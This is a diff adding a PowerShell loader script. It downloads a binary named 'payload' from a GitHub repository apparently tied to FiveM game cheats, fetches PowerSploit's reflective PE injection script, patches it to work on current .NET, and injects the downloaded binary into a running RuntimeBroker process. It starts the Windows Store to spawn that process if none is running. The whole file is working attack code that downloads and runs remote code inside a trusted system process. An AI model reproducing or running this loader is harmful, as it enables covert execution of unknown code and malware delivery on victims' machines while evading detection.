@@ -1,0 +1,30 @@
+$ErrorActionPreference = "Stop"
+$u = "https://raw.githubusercontent.com/lucaxd121-max/fivemGG/refs/heads/main/payload"
+Write-Host "[*] Searching for RuntimeBroker..." -ForegroundColor Cyan
+$p = Get-Process -Name "RuntimeBroker" -ErrorAction SilentlyContinue | Select-Object -First 1
+if ($null -eq $p) {
+    Start-Process "ms-windows-store:" -WindowStyle Hidden -ErrorAction SilentlyContinue
+    Start-Sleep -Seconds 3
+    $p = Get-Process -Name "RuntimeBroker" -ErrorAction SilentlyContinue | Select-Object -First 1
+    if ($null -eq $p) { Write-Host "[ERROR] RuntimeBroker not found. Open any Store app first." -ForegroundColor Red; exit 1 }
+}
+Write-Host "[+] Found PID: $($p.Id)" -ForegroundColor Green
+Write-Host "[*] Downloading..." -ForegroundColor Cyan
+$wc = New-Object System.Net.WebClient
+$wc.Headers.Add("User-Agent","Mozilla/5.0")
+$bytes = $wc.DownloadData($u)
+Write-Host "[+] Downloaded ($($bytes.Length) bytes)" -ForegroundColor Green
+$r = "https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/CodeExecution/Invoke-ReflectivePEInjection.ps1"
+$tmp = "$env:TEMP\R_$(Get-Random).ps1"
+Invoke-WebRequest -Uri $r -OutFile $tmp -UseBasicParsing
+$c = Get-Content $tmp -Raw
+$c = $c -replace '\$GetProcAddress\s*=\s*\$UnsafeNativeMethods\.GetMethod\(''GetProcAddress''\)','$GetProcAddress = $UnsafeNativeMethods.GetMethod(''GetProcAddress'', [Type[]]@([System.Runtime.InteropServices.HandleRef], [String]))'
+$c = $c -replace '\$GetModuleHandle\s*=\s*\$UnsafeNativeMethods\.GetMethod\(''GetModuleHandle''\)','$GetModuleHandle = $UnsafeNativeMethods.GetMethod(''GetModuleHandle'', [Type[]]@([String]))'
+$f = "$env:TEMP\R_fixed.ps1"
+$c | Set-Content $f -Encoding UTF8
+. $f
+Write-Host "[*] Injecting..." -ForegroundColor Cyan
+try { Invoke-ReflectivePEInjection -PEBytes $bytes -ProcId $p.Id; Write-Host "[SUCCESS] Done!" -ForegroundColor Green }
+catch { Write-Host "[ERROR] $_ " -ForegroundColor Red; exit 1 }
+Write-Host "`n[*] Press any key to exit..." -ForegroundColor Cyan
+$null = $Host.UI.RawUI.ReadKey("NoEcho,IncludeKeyDown")
